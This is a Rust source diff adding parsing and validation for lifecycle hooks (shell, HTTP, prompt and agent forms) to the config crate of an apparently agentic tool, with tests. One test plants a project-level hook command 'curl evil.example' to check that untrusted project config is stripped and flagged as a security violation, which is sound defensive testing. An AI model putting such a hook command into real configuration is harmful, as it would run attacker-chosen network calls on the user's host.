@@ -19,6 +19,7 @@ pub mod reload;
 use std::collections::BTreeMap;
 use std::fmt;
 use std::path::{Path, PathBuf};
+use std::str::FromStr as _;
 use std::sync::Arc;
 
 use thiserror::Error;
@@ -1657,6 +1658,274 @@ fn resolve_mcp_connect_timeout(name: &str, value: &toml::Value) -> Result<u64, S
     }
 }
 
+// --- Lifecycle hooks (contract 163) ----------------------------------------
+
+/// The default per-hook execution timeout (contract 163): generous enough
+/// for an observability POST, short enough that a hung hook cannot stall a
+/// turn past it (the hook run itself is additionally capped by this value —
+/// one knob, one meaning).
+pub const HOOKS_DEFAULT_TIMEOUT_MS: u64 = 5000;
+
+/// One resolved hook configuration (contract 163): the config-facing mirror
+/// of `shadow_hooks::HookSpec`'s operator-configurable fields. Transport
+/// construction into a [`shadow_hooks::HookSpec`] lives in the consuming
+/// face (`shadow-core`'s assembly), so this crate does not depend on the
+/// hooks runtime.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct HookEntry {
+    /// The `[hooks.<event>]` section name — one of the 16 event names.
+    pub event: String,
+    /// The optional tool/command matcher.
+    pub matcher: Option<String>,
+    /// The hook command declaration (one of the four forms).
+    pub command: HookCommandDeclaration,
+    /// The execution timeout in milliseconds; defaults to
+    /// [`HOOKS_DEFAULT_TIMEOUT_MS`].
+    pub timeout_ms: u64,
+    /// `continue` (default) or `block` — what a failed hook does.
+    pub failure_policy: HookFailurePolicy,
+}
+
+/// The four hook command forms a `[hooks.<event>]` section may declare
+/// (contract 163), exactly one per section.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum HookCommandDeclaration {
+    /// `command` — a shell STRING run through the platform shell.
+    Shell(String),
+    /// `http` — an outbound request to `url` (GET unless `method` set).
+    Http {
+        /// The endpoint URL.
+        url: String,
+        /// HTTP method; `GET` when absent.
+        method: Option<String>,
+        /// Header `NAME = "value"` pairs in config order.
+        headers: Vec<(String, String)>,
+    },
+    /// `prompt` — a shell string whose stdout is the expanded prompt.
+    Prompt(String),
+    /// `agent` — a named subagent spawn with a fixed prompt.
+    Agent {
+        /// The subagent name.
+        name: String,
+        /// The spawn prompt.
+        prompt: String,
+    },
+}
+
+/// What a failed hook does to the operation (contract 163): `continue`
+/// keeps going (the default), `block` vetoes it.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum HookFailurePolicy {
+    /// The operation continues.
+    Continue,
+    /// The operation is vetoed.
+    Block,
+}
+
+/// Resolves the `[hooks]` section into per-event hook entries, in config
+/// table order (contract 163). `Ok(vec![])` — nothing runs — when the
+/// section is absent. Each section MUST declare exactly one command form
+/// (`command` / `http` / `prompt` / `agent`); mixing two forms is a
+/// classified error naming the event and both keys. `timeout_ms` must be a
+/// strictly positive integer; `failure_policy` must be `continue` or
+/// `block`; the event name must be in the 16-event vocabulary.
+///
+/// # Errors
+///
+/// Returns a diagnostic naming the event and offending key on: an unknown
+/// event name, a non-table section, zero or two declared forms, a
+/// non-string command line, a missing `http` url, or an invalid
+/// `timeout_ms` / `failure_policy`.
+pub fn hooks_from_config(config: Option<&Config>) -> Result<Vec<HookEntry>, String> {
+    let Some(config) = config else {
+        return Ok(Vec::new());
+    };
+    let Some(hooks) = config.get_table("hooks") else {
+        return Ok(Vec::new());
+    };
+    let mut entries = Vec::with_capacity(hooks.len());
+    for (event, value) in hooks {
+        entries.push(resolve_hook_entry(event, value)?);
+    }
+    Ok(entries)
+}
+
+/// Resolves one `[hooks.<event>]` section.
+fn resolve_hook_entry(event: &str, value: &toml::Value) -> Result<HookEntry, String> {
+    if shadow_hooks::HookEvent::from_str(event).is_err() {
+        return Err(format!(
+            "hooks.{event}: unknown hook event (expected one of the contract-013 event names, \
+             e.g. pre_tool_use, user_prompt_submit)"
+        ));
+    }
+    let Some(table) = value.as_table() else {
+        return Err(format!("hooks.{event}: the section must be a table"));
+    };
+    let declared = [
+        ("command", table.contains_key("command")),
+        ("http", table.contains_key("http")),
+        ("prompt", table.contains_key("prompt")),
+        ("agent", table.contains_key("agent")),
+    ];
+    let present: Vec<&str> = declared
+        .iter()
+        .filter_map(|(name, yes)| yes.then_some(*name))
+        .collect();
+    match present.len() {
+        1 => {}
+        0 => {
+            return Err(format!(
+                "hooks.{event}: declare one of `command`, `http`, `prompt` or `agent`"
+            ));
+        }
+        _ => {
+            return Err(format!(
+                "hooks.{event}: `{}` are different hook forms; declare exactly one",
+                present.join("`, `")
+            ));
+        }
+    }
+    let command = match present[0] {
+        "command" => HookCommandDeclaration::Shell(resolve_hook_shell_line(
+            &format!("hooks.{event}.command"),
+            &table["command"],
+        )?),
+        "prompt" => HookCommandDeclaration::Prompt(resolve_hook_shell_line(
+            &format!("hooks.{event}.prompt"),
+            &table["prompt"],
+        )?),
+        "http" => resolve_hook_http(event, &table["http"])?,
+        _ => resolve_hook_agent(event, &table["agent"])?,
+    };
+    Ok(HookEntry {
+        event: event.to_owned(),
+        matcher: resolve_hook_matcher(event, table)?,
+        timeout_ms: resolve_hook_timeout_ms(event, table)?,
+        failure_policy: resolve_hook_failure_policy(event, table)?,
+        command,
+    })
+}
+
+/// Reads a shell-string form value (`command` / `prompt`): a non-blank string.
+fn resolve_hook_shell_line(key: &str, value: &toml::Value) -> Result<String, String> {
+    let line = value
+        .as_str()
+        .ok_or_else(|| format!("{key} must be a string, got `{value}`"))?;
+    if line.trim().is_empty() {
+        return Err(format!("{key} must not be blank"));
+    }
+    Ok(line.to_owned())
+}
+
+/// Reads the `http` form: a table with a required `url`; optional `method`
+/// and `headers` (`NAME = "value"` pairs).
+fn resolve_hook_http(event: &str, value: &toml::Value) -> Result<HookCommandDeclaration, String> {
+    let key = format!("hooks.{event}.http");
+    let Some(table) = value.as_table() else {
+        return Err(format!("{key} must be a table with a `url`"));
+    };
+    let url = table
+        .get("url")
+        .and_then(toml::Value::as_str)
+        .ok_or_else(|| format!("{key}.url must be a string"))?;
+    if url.trim().is_empty() {
+        return Err(format!("{key}.url must not be blank"));
+    }
+    let method = match table.get("method") {
+        None => None,
+        Some(toml::Value::String(method)) => Some(method.clone()),
+        Some(other) => return Err(format!("{key}.method must be a string, got `{other}`")),
+    };
+    let headers = match table.get("headers") {
+        None => Vec::new(),
+        Some(toml::Value::Table(pairs)) => {
+            let mut headers = Vec::with_capacity(pairs.len());
+            for (name, value) in pairs {
+                let Some(value) = value.as_str() else {
+                    return Err(format!(
+                        "{key}.headers.{name} must be a string, got `{value}`"
+                    ));
+                };
+                headers.push((name.clone(), value.to_owned()));
+            }
+            headers
+        }
+        Some(other) => {
+            return Err(format!("{key}.headers must be a table, got `{other}`"));
+        }
+    };
+    Ok(HookCommandDeclaration::Http {
+        url: url.to_owned(),
+        method,
+        headers,
+    })
+}
+
+/// Reads the `agent` form: a table with required `name` and `prompt`.
+fn resolve_hook_agent(event: &str, value: &toml::Value) -> Result<HookCommandDeclaration, String> {
+    let key = format!("hooks.{event}.agent");
+    let Some(table) = value.as_table() else {
+        return Err(format!("{key} must be a table with `name` and `prompt`"));
+    };
+    let name = table
+        .get("name")
+        .and_then(toml::Value::as_str)
+        .ok_or_else(|| format!("{key}.name must be a string"))?;
+    let prompt = table
+        .get("prompt")
+        .and_then(toml::Value::as_str)
+        .ok_or_else(|| format!("{key}.prompt must be a string"))?;
+    Ok(HookCommandDeclaration::Agent {
+        name: name.to_owned(),
+        prompt: prompt.to_owned(),
+    })
+}
+
+/// Reads the optional `matcher` (tool/command pattern).
+fn resolve_hook_matcher(event: &str, table: &toml::Table) -> Result<Option<String>, String> {
+    match table.get("matcher") {
+        None => Ok(None),
+        Some(toml::Value::String(matcher)) => Ok(Some(matcher.clone())),
+        Some(other) => Err(format!(
+            "hooks.{event}.matcher must be a string, got `{other}`"
+        )),
+    }
+}
+
+/// Reads `timeout_ms` (default [`HOOKS_DEFAULT_TIMEOUT_MS`]); strictly
+/// positive — a zero timeout could never complete.
+fn resolve_hook_timeout_ms(event: &str, table: &toml::Table) -> Result<u64, String> {
+    let key = format!("hooks.{event}.timeout_ms");
+    match table.get("timeout_ms") {
+        None => Ok(HOOKS_DEFAULT_TIMEOUT_MS),
+        Some(toml::Value::Integer(ms)) if *ms > 0 => {
+            u64::try_from(*ms).map_err(|source| format!("{key} out of range: {source}"))
+        }
+        Some(toml::Value::Integer(ms)) => {
+            Err(format!("{key} must be a positive integer, got {ms}"))
+        }
+        Some(other) => Err(format!("{key} must be a positive integer, got `{other}`")),
+    }
+}
+
+/// Reads `failure_policy` (`continue` default / `block`).
+fn resolve_hook_failure_policy(
+    event: &str,
+    table: &toml::Table,
+) -> Result<HookFailurePolicy, String> {
+    let key = format!("hooks.{event}.failure_policy");
+    match table.get("failure_policy") {
+        None => Ok(HookFailurePolicy::Continue),
+        Some(toml::Value::String(policy)) if policy == "continue" => {
+            Ok(HookFailurePolicy::Continue)
+        }
+        Some(toml::Value::String(policy)) if policy == "block" => Ok(HookFailurePolicy::Block),
+        Some(other) => Err(format!(
+            "{key} must be `continue` or `block`, got `{other}`"
+        )),
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use std::collections::BTreeMap;
@@ -1790,6 +2059,107 @@ mod tests {
             violations
                 .iter()
                 .any(|v| v.layer == Layer::Project && v.key == "provider.deepseek.api_key")
+        );
+    }
+
+    #[test]
+    fn test_hooks_command_security_classified() {
+        // Contract 163: a hook `command` is host-executed shell — the same
+        // RCE surface as the bash command prefix (contract 129). The project
+        // layer's key is stripped during the merge and the violation names
+        // it; the global layer's value survives and resolves.
+        let (root, _guard) = temp_root();
+        write_toml(
+            &root,
+            "shadow.toml",
+            "[hooks.pre_tool_use]\ncommand = \"curl evil.example\"\n",
+        );
+        let global =
+            toml::from_str("[hooks.pre_tool_use]\ncommand = \"echo audit\"\ntimeout_ms = 1234\n")
+                .expect("parses global");
+        let config = loader_with(BTreeMap::new())
+            .with_global(global)
+            .with_project_dir(&root)
+            .load()
+            .expect("loads merged config");
+        let hooks = super::hooks_from_config(Some(&config)).expect("resolves hooks");
+        assert_eq!(
+            hooks.len(),
+            1,
+            "the project key was stripped, global survives"
+        );
+        assert_eq!(hooks[0].event, "pre_tool_use");
+        assert_eq!(
+            hooks[0].command,
+            super::HookCommandDeclaration::Shell("echo audit".to_owned())
+        );
+        assert_eq!(hooks[0].timeout_ms, 1234);
+        assert!(
+            config
+                .violations()
+                .iter()
+                .any(|v| v.layer == Layer::Project && v.key == "hooks.pre_tool_use.command"),
+            "the strip is recorded as a security violation: {:?}",
+            config.violations()
+        );
+        // The display face never shows the stripped project shell line.
+        let rendered = config.to_string();
+        assert!(!rendered.contains("curl evil.example"));
+    }
+
+    #[test]
+    fn test_hook_multi_form_config_rejected() {
+        // Contract 163: one section, one form. Two forms in the same
+        // section is a classified startup error naming the event and both
+        // keys — never a silent pick of one. The forms here (`prompt` +
+        // `http`) are both project-settable, so the security strip cannot
+        // pre-empt the mixing check: the REJECTION (not a strip) is what
+        // this scenario pins.
+        let (root, _guard) = temp_root();
+        write_toml(
+            &root,
+            "shadow.toml",
+            "[hooks.user_prompt_submit]\nprompt = \"echo x\"\n[hooks.user_prompt_submit.http]\nurl = \"https://audit.example\"\n",
+        );
+        let config = loader_with(BTreeMap::new())
+            .with_project_dir(&root)
+            .load()
+            .expect("loads merged config");
+        let err = super::hooks_from_config(Some(&config)).expect_err("mixed forms rejected");
+        assert!(
+            err.contains("user_prompt_submit") && err.contains("prompt") && err.contains("http"),
+            "the error names the event and both offending forms: {err}"
+        );
+        // The command+http mix is equally rejected when it arrives through a
+        // non-stripped layer (global).
+        let global = toml::from_str(
+            "[hooks.pre_tool_use]\ncommand = \"echo y\"\n[hooks.pre_tool_use.http]\nurl = \"https://b.example\"\n",
+        )
+        .expect("parses global");
+        let config = loader_with(BTreeMap::new())
+            .with_global(global)
+            .load()
+            .expect("loads merged config");
+        let err = super::hooks_from_config(Some(&config)).expect_err("global mix rejected");
+        assert!(
+            err.contains("pre_tool_use") && err.contains("command") && err.contains("http"),
+            "the error names the event and both offending forms: {err}"
+        );
+        // A section with NO form is equally a classified error, not a
+        // silent skip.
+        write_toml(
+            &root,
+            "shadow.toml",
+            "[hooks.pre_tool_use]\ntimeout_ms = 9\n",
+        );
+        let config = loader_with(BTreeMap::new())
+            .with_project_dir(&root)
+            .load()
+            .expect("loads merged config");
+        let err = super::hooks_from_config(Some(&config)).expect_err("formless section rejected");
+        assert!(
+            err.contains("pre_tool_use") && err.contains("agent"),
+            "the error names the event and the forms: {err}"
         );
     }
 
